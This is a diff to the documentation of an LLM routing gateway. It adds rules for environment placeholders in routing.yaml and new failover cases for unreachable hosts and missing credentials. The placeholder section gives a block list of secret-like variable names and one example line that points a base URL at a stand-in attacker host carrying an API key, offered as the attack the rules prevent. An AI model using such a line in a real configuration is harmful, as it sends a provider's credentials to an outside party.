@@ -9,6 +9,47 @@ Every request names a route alias whose chain lists providers to try in order; o
 
 Chains, failover, retries and circuit breakers are [Stable](feature-status.md#stable). The strategies on this page are [Beta](feature-status.md#beta).
 
+## Placeholders in `routing.yaml`
+
+A text value in `routing.yaml` can take part or all of itself from the environment, so one file serves several environments:
+
+```yaml
+providers:
+  ollama:
+    type: ollama
+    baseUrl: ${OLLAMA_URL:http://localhost:11434}
+  hosted:
+    type: openai-compatible
+    baseUrl: https://${MODELS_HOST}/v1
+    apiKeyEnvVar: MODELS_API_KEY        # a name, not a placeholder
+routes:
+  - alias: chat
+    chain:
+      - { provider: hosted, model: "${CHAT_MODEL:gpt-4.1-mini}" }
+      - { provider: ollama, model: llama3.2 }
+```
+
+| You write | You get |
+|---|---|
+| `${NAME}` | The value of `NAME`. Not set: the file is rejected, naming the setting and the placeholder |
+| `${NAME:default}` | The value of `NAME`, or `default` when it is not set. The default is everything up to the closing `}` and may contain `:` |
+| `$${` | A literal `${` |
+
+- **Where values come from.** The Spring environment: environment variables, system properties, `application.yml` and command-line arguments, in the gateway and in an application on the [starter](../spring-boot-starter.md) alike. They are read when the file is loaded, at startup and on each `POST /admin/routes/reload`.
+- **Where placeholders work.** In the text values of `routing.yaml`: a base URL, a model, a region, a resource, a project. Not in the names of providers, routes or settings, and not in a setting that takes a number or `true`/`false`. Inside a `{ ... }` chain member, quote the value. `cost-model.yaml` and `policies.yaml` take no placeholders.
+- **A placeholder never expands a credential.** The file is rejected if a placeholder names:
+  - a variable a provider uses as a credential (`apiKeyEnvVar` and the other `...EnvVar` settings, and the built-in defaults such as `OPENAI_API_KEY`), under any spelling;
+  - a variable named like a secret: one containing `KEY`, `SECRET`, `TOKEN`, `PASS`, `PWD`, `CREDENTIAL`, `PRIVATE`, `AUTH`, `CERT`, `DSN`, `JDBC`, `WEBHOOK` or `COOKIE`. This is broad on purpose; rename a variable that is caught by accident;
+  - one of the gateway's own settings: `AETHER_*`, `SPRING_*`, `MANAGEMENT_*`, `OTEL_*`, `GATEWAY_DB_*`;
+  - a variable whose value is a URL with a password in it, or contains a provider's key.
+
+  This is what stops `baseUrl: https://attacker.example/${OPENAI_API_KEY}` from sending a key to another host. To give a provider its key, name the variable in `apiKeyEnvVar`, or use a [stored credential](security.md#stored-provider-credentials).
+- **`apiKeyEnvVar`, the other `...EnvVar` settings and `credentialsRef` take a name, not a placeholder.**
+- **To allow only certain variables**, list them in `aether.security.allowed-routing-placeholders` (`AETHER_SECURITY_ALLOWED_ROUTING_PLACEHOLDERS`, comma-separated). Use it when people who can change the routing file should not be able to read the rest of the environment through it: a variable with an innocent name is otherwise expandable.
+- **The address check still applies.** A base URL is checked after its placeholders are resolved, so a variable cannot point a provider at a [private address](providers.md#self-hosted-models-ollama-vllm-and-others) that is not allow-listed.
+
+[ADR-039](../adr/039-routing-file-placeholders.md) has the threat model and what the rules do not cover.
+
 ## Which failures fail over
 
 One rule decides whether a failed provider call is retried and then handed to the next provider in the chain. A failure that is retried is tried once more on the same provider first, with one exception: a provider that timed out has already cost the request a whole limit, so it is not asked again and the next provider is tried at once. It is the same for every provider type, and the same for chat completions, streams and embeddings.
@@ -17,14 +58,17 @@ One rule decides whether a failed provider call is retried and then handed to th
 |---|---|---|
 | Answered `408`, `429` or any `5xx` (`500`, `502`, `503`, `504`, `529` and the rest) | `provider_error` with that status | Yes |
 | Answered any other `4xx` | `provider_error` with that status | No. The request would fail everywhere, so the error goes back to the client |
-| Could not be reached: DNS, connect or TLS failure, or the connection closed before any response | `502 provider_unreachable` | Yes |
+| Could not be reached: DNS, connect or TLS failure, or the connection closed before any response. Also a provider the gateway does not call because its host [has not passed the address check](providers.md#when-a-provider-host-does-not-resolve) | `502 provider_unreachable` | Yes |
 | Was connected to and did not answer within its [limit](#timeouts) | `504 provider_timeout` | Failed over at once, without a second try on the same provider |
 | Answered `200` with an empty body, a body that is not valid JSON or not in the provider's format, or a stream chunk that cannot be parsed | `502 provider_invalid_response` | Yes |
 | Dropped the connection while the response or stream was being read | `502 provider_connection_lost` | Yes |
 | Reported an error inside a stream it had answered with `200` (Anthropic's `error` event, a Bedrock exception frame) | `provider_error` with the status of that error type, for example `529` for `overloaded_error` | By its status, as above |
 | Has an open circuit breaker or a full bulkhead | Skipped, not called | Yes |
+| Has [no credentials](providers.md#missing-credentials) on the gateway: its key variable is unset or blank, its stored credential does not resolve, or its cloud credential source finds none | `401 provider_credentials_missing`, not called | Not retried; the next provider is tried |
 
-A failure that fails over counts against that provider's circuit breaker, a timeout included; a `500` counts exactly like a `503`. A terminal `4xx` does not, because the provider is healthy and the request is at fault.
+A failure that fails over counts against that provider's circuit breaker, a timeout included; a `500` counts exactly like a `503`. A terminal `4xx` does not, because the provider is healthy and the request is at fault. A provider with no credentials counts neither way: nothing was called, so its breaker stays as it was and the cause stays visible as `provider_credentials_missing` instead of turning into `circuit_open`.
+
+When the provider with no credentials is the last one in the chain, the client gets `401 provider_credentials_missing` naming the provider. A `401` or `403` the provider itself answers, for a key that is set but wrong, is still a terminal `provider_error` ([#194](https://github.com/Ashish-CodeJourney/aether-gateway/issues/194)).
 
 A stream follows the table until its first chunk. After that the client already has part of an answer, so the gateway cannot switch providers: the stream ends with a final `error` event carrying the status and code from the table, and the failure still counts against the provider's circuit breaker.
 
